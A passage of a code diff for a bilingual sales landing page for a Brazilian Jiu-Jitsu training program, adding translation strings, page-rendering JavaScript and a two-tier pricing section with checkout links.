realmente compite.','2.jpg']]}
+      };
+      translations.en.buttons.startToday='UNLOCK THE COMPLETE SYSTEM';translations.es.buttons.startToday='EMPIEZA A ENTRENAR HOY';translations.en.value={label:'EVERYTHING INCLUDED TODAY',title:'Everything You Need To Become A Better Grappler.',intro:'The JiuForge Performance Method™ combines strength, conditioning, grip development, recovery and mobility into one structured system built to help you perform better on the mats and train with more intent between sessions.<br><br>Every block is designed to make you more durable, more explosive and more ready for the demands of real competition.',library:'Elite Technique Video Vault',system:'Competition Performance System',manual:'Performance Blueprint',lifetime:'Lifetime Access',today:'LIMITED-TIME LAUNCH OFFER',details:'✓ Instant Digital Access&nbsp;&nbsp; · &nbsp;&nbsp;✓ Lifetime Updates&nbsp;&nbsp; · &nbsp;&nbsp;✓ Secure Checkout',micro:'Train Smarter.<br>Recover Faster.<br>Dominate Longer.'};translations.es.value={label:'TODO INCLUIDO HOY',title:'Más que una guía.<br><span class="blue">Un sistema completo de rendimiento BJJ.</span>',intro:'Todo lo que necesitas para desarrollar fuerza, mejorar tu acondicionamiento, aumentar tu agarre, recuperarte más rápido y rendir mejor en el tatami.<br><br>Diseñado para atletas de Jiu-Jitsu Brasileño de cualquier nivel.',library:'Biblioteca exclusiva de técnicas',system:'Sistema estructurado de rendimiento',manual:'Manual de entrenamiento de más de 100 páginas',lifetime:'Acceso de por vida',today:'OFERTA DE LANZAMIENTO POR TIEMPO LIMITADO',details:'✓ Descarga instantánea&nbsp;&nbsp; · &nbsp;&nbsp;✓ Actualizaciones de por vida&nbsp;&nbsp; · &nbsp;&nbsp;✓ Pago seguro',micro:'Entrena mejor.<br>Recupérate más rápido.<br>Domina durante más tiempo.'};
+      translations.en.buttons.essentials='GET ESSENTIALS';translations.en.buttons.pro='START TRAINING TODAY';translations.en.plans={label:'CHOOSE YOUR TRAINING SYSTEM',title:'Find the perfect plan for your journey.',intro:"Whether you're just getting started or preparing to dominate competitions, there's a JiuForge system built for your goals.",micro:'Train Smarter.<br>Recover Faster.<br>Roll Longer.<br>Become More Dangerous.',essentialsKicker:'BEST FOR BEGINNERS',essentialsName:'JIUFORGE ESSENTIALS',essentialsText:'Build a stronger foundation with the essential off-mat training system for Brazilian Jiu-Jitsu.',proKicker:'THE COMPLETE SYSTEM',popular:'★ MOST POPULAR',proName:'JIUFORGE PERFORMANCE PRO',proText:'Unlock the complete JiuForge Performance System with exclusive video instruction and advanced training protocols.',payment:'One-time payment',essentials:['✓ Complete Performance Blueprint','✓ Strength Fundamentals','✓ Conditioning Basics','✓ Mobility Routines','✓ Weekly Training Structure','✓ Instant Download','✓ Lifetime Access'],pro:['✓ Complete Performance System','✓ Exclusive Technique Video Library','✓ Guard Passing Tutorials','✓ Submission Tutorials','✓ Competition Drills','✓ Advanced Strength Programming','✓ Recovery System','✓ Grip Training Protocols','✓ Lifetime Updates','✓ Instant Download'],compareEssentials:'✓ Performance Blueprint<br>✓ Core Training<br>✓ Competition Basics',comparePro:'✓ Performance Method™<br>✓ Video Library<br>✓ Guard Passing<br>✓ Submission Tutorials<br>✓ Competition Drills<br>✓ Recovery Protocols<br>✓ Lifetime Updates',secure:'▣ Secure Checkout',download:'⚡ Instant Download',lifetime:'∞ Lifetime Access',guarantee:'▣ 30-Day Money Back Guarantee'};translations.es.buttons.essentials='OBTENER ESSENTIALS';translations.es.buttons.pro='EMPIEZA A ENTRENAR HOY';translations.es.plans={label:'ELIGE TU SISTEMA DE ENTRENAMIENTO',title:'Encuentra el plan perfecto para tu camino.',intro:'Tanto si estás empezando como si te preparas para dominar las competiciones, existe un sistema JiuForge para tus objetivos.',micro:'Entrena mejor.<br>Recupérate más rápido.<br>Rueda más tiempo.<br>Vuélvete más peligroso.',essentialsKicker:'IDEAL PARA PRINCIPIANTES',essentialsName:'JIUFORGE ESSENTIALS',essentialsText:'Construye una base más fuerte con el sistema esencial fuera del tatami para Jiu-Jitsu Brasileño.',proKicker:'EL SISTEMA COMPLETO',popular:'★ EL MÁS ELEGIDO',proName:'JIUFORGE PERFORMANCE PRO',proText:'Desbloquea el sistema completo JiuForge con instrucción exclusiva en vídeo y protocolos avanzados.',payment:'Pago único',essentials:['✓ Manual de entrenamiento de 50 páginas','✓ Fundamentos de fuerza','✓ Bases de acondicionamiento','✓ Rutinas de movilidad','✓ Estructura semanal de entrenamiento','✓ Descarga instantánea','✓ Acceso de por vida'],pro:['✓ Manual completo de más de 100 páginas','✓ Biblioteca exclusiva de técnicas','✓ Tutoriales de pase de guardia','✓ Tutoriales de sumisiones','✓ Drills de competición','✓ Programación avanzada de fuerza','✓ Sistema de recuperación','✓ Protocolos de agarre','✓ Actualizaciones de por vida','✓ Descarga instantánea'],compareEssentials:'✓ 50 páginas<br>✓ Entrenamiento base<br>✓ Manual de entrenamiento',comparePro:'✓ Más de 100 páginas<br>✓ Biblioteca de vídeos<br>✓ Pase de guardia<br>✓ Tutoriales de sumisiones<br>✓ Drills de competición<br>✓ Protocolos de recuperación<br>✓ Actualizaciones de por vida',secure:'▣ Pago seguro',download:'⚡ Descarga instantánea',lifetime:'∞ Acceso de por vida',guarantee:'▣ Garantía de devolución de 30 días'};translations.pt = translations.pt || {}; translations.pt.hero = translations.pt.hero || {}; translations.pt.hero.titleStart = 'PARE DE<br class="mobile-only">FICAR SEM GÁS.'; translations.pt.hero.titleEnd = 'DOMINE<br class="mobile-only">CADA ROUND.';
+      const get=(obj,path)=>path.split('.').reduce((value,key)=>value?.[key],obj);const htmlEscape=value=>String(value).replace(/[&<>"']/g,char=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[char]));let language=localStorage.getItem('language')==='es'?'es':'en';
+      function applyTranslations(){const t=translations[language]||translations.en;document.documentElement.lang=language;document.querySelectorAll('[data-i18n]').forEach(element=>{const value=get(t,element.dataset.i18n);if(value!==undefined)element.innerHTML=value});document.querySelectorAll('[data-lang]').forEach(button=>{button.classList.toggle('active',button.dataset.lang===language)});document.getElementById('problemCards').innerHTML=t.problems.map((item,index)=>`<article><small>0${index+1}</small><div><h3>${htmlEscape(item[0])}</h3><p>${htmlEscape(item[1])}</p></div><b>×</b></article>`).join('');document.getElementById('qualities').innerHTML=t.qualities.map((item,index)=>`<div><span>0${index+1}</span><strong>${htmlEscape(item)}</strong><b>→</b></div>`).join('');document.getElementById('features').innerHTML=t.includedItems.map((item,index)=>`<article><span class="feature-icon blue">${index?'✓':'✦'}</span><h3>${htmlEscape(item)}</h3><p>${htmlEscape(t.includedDescriptions?.[index] || (language==='es'?'Manual completo con progresiones claras para grapplers.':'A premium performance framework built for grapplers.'))}</p></article>`).join('');document.getElementById('outcomes').innerHTML=t.outcomes.map((item,index)=>`<div><span>0${index+1}</span><strong>${htmlEscape(item)}</strong></div>`).join('');document.getElementById('reviews').innerHTML=t.reviews.map(item=>`<article class="review"><div class="blue">★★★★★</div><p>“${htmlEscape(item[2])}”</p><div class="reviewer"><img src="${item[3]}" class="testimonial-avatar" alt="${htmlEscape(item[0])}"><span><b>${htmlEscape(item[0])}</b><br>${htmlEscape(item[1])}</span></div></article>`).join('');document.getElementById('faqs').innerHTML=t.faq.questions.map((question,index)=>`<button class="faq-row" data-faq-index="${index}"><b>0${index+1}</b> ${htmlEscape(question)}<p>${htmlEscape(t.faq.answers[index])}</p></button>`).join('');document.getElementById('essentialsFeatures').innerHTML=t.plans.essentials.map(item=>`<span>✓ ${htmlEscape(item)}</span>`).join('');document.getElementById('proFeatures').innerHTML=t.plans.pro.map(item=>`<span>✓ ${htmlEscape(item)}</span>`).join('');document.querySelectorAll('[data-faq-index]').forEach(item=>item.addEventListener('click',()=>item.classList.toggle('open')))}
+      document.querySelectorAll('[data-lang]').forEach(button=>button.addEventListener('click',()=>{language=button.dataset.lang;localStorage.setItem('language',language);applyTranslations()}));applyTranslations();
+      const pricingSection=document.querySelector('.section.plans');
+      if(pricingSection){
+        pricingSection.innerHTML=`
+          <div class="plans-intro-block">
+            <div class="label">CHOOSE YOUR TRAINING SYSTEM</div>
+            <h2>Choose the training system that matches your ambition.</h2>
+          </div>
+          
+          <div class="plan-grid new-pricing-grid">
+            <article class="plan starter-plan">
+              <h3>JIUFORGE STARTER</h3>
+              <div class="plan-price">$5</div>
+              <div class="plan-subtitle">Build the foundation every grappler needs.</div>
+              <p>Perfect for beginners and recreational athletes who want a structured off-the-mat training system without unnecessary complexity.</p>
+              <div class="plan-features">
+                <span>50-Page Performance Blueprint</span>
+                <span>Strength Fundamentals</span>
+                <span>Conditioning Basics</span>
+                <span>Weekly Training Structure</span>
+                <span>Mobility Routines</span>
+                <span>Instant Access</span>
+                <span>Lifetime Access</span>
+              </div>
+              <button class="outline" onclick="window.location.href='https://pay.hotmart.com/U107126878P?checkoutMode=10&bid=1786517798021'">Choose Starter</button>
+            </article>
+
+            <article class="plan pro elite-plan">
+              <span class="popular">★ MOST POPULAR</span>
+              <h3>JIUFORGE ELITE</h3>
+              <div class="plan-price">$9.90</div>
+              <div class="plan-subtitle">Everything inside Starter plus the complete competition performance system.</div>
+              <p>Built for athletes who want to dominate every round through elite conditioning, strength, recovery and technical development.</p>
+              <div class="plan-features">
+                <span>Complete 100+ Page Performance System</span>
+                <span>Elite Technique Video Vault</span>
+                <span>Guard Passing Masterclass</span>
+                <span>High Percentage Submission Series</span>
+                <span>Competition Drill Library</span>
+                <span>Grip Domination System</span>
+                <span>Recovery Blueprint</span>
+                <span>Advanced Strength Programming</span>
+                <span>Lifetime Updates</span>
+                <span>Instant Access</span>
+              </div>
+              <button class="cta" onclick="window.location.href='https://pay.hotmart.com/F107120062P?checkoutMode=10&bid=1786518114362'" style="width: 100%;">Unlock Elite</button>
+            </article>
+          </div>
+
+          <div class="pricing-value-label">Only <span class="blue">$4.90</span> more for the complete system.</div>
+
+          <div class="pricing-table">
+            <div class="pt-header">
+              <div class="pt-col feature-col">Feature</div>
+              <div class="pt-col starter-col">Starter</div>
+              <div class="pt-col elite-col">Elite</div>
+            </div>
+            <div class="pt-row"><div class="pt-col feature-col">Performance Blueprint</div><div class="pt-col starter-col">✓</div><div class="pt-col elite-col blue-check">✓</div></div>
+            <div class="pt-row"><div class="pt-col feature-col">Competition Conditioning</div><div class="pt-col starter-col">✓</div><div class="pt-col elite-col blue-check">✓</div></div>
+            <div class="pt-row"><div class="pt-col feature-col">Grip Training</div><div class="pt-col starter-col empty">—</div><div class="pt-col elite-col blue-check">✓</div></div>
+            <div class="pt-row"><div class="pt-col feature-col">Elite Video Vault</div><div class="pt-col starter-col empty">—</div><div class="pt-col elite-col blue-check">✓</div></div>
+            <div class="pt-row"><div class="pt-col feature-col">Guard Passing Course</div><div class="pt-col starter-col empty">—</div><div class="pt-col elite-col blue-check">✓</div></div>
+            <div class="pt-row"><div class="pt-col feature-col">Submission Library</div><div class="pt-col starter-col empty">—</div><div class="pt-col elite-col blue-check">✓</div></div>
+            <div class="pt-row"><div class="pt-col feature-col">Competition Drills</div><div class="pt-col starter-col empty">—</div><div class="pt-col elite-col blue-check">✓</div></div>
+            <div class="pt-row"><div class="pt-col feature-col">Recovery Blueprint</div><div class="pt-col starter-col empty">—</div><div class="pt-col elite-col blue-check">✓</div></div>
+            <div class="pt-row"><div class="pt-col feature-col">Lifetime Updates</div><div class="pt-col starter-col">✓</div><div class="pt-col elite-col blue-check">✓</div></div>
+          </div>
+          
+          <div class="table-microcopy">Most athletes choose Elite because it includes every protocol needed to maximize performance on the mats.</div>
+          
+          <div class="plan-trust" style="margin-top: 30px;">
+            <span>✔ Secure Checkout</span>
+            <span>✔ Instant Digital Access</span>
+            <span>✔ 30-Day Money Back Guarantee</span>
+          </div>`;
+      }
+    </script>
+  </body>
+</html>
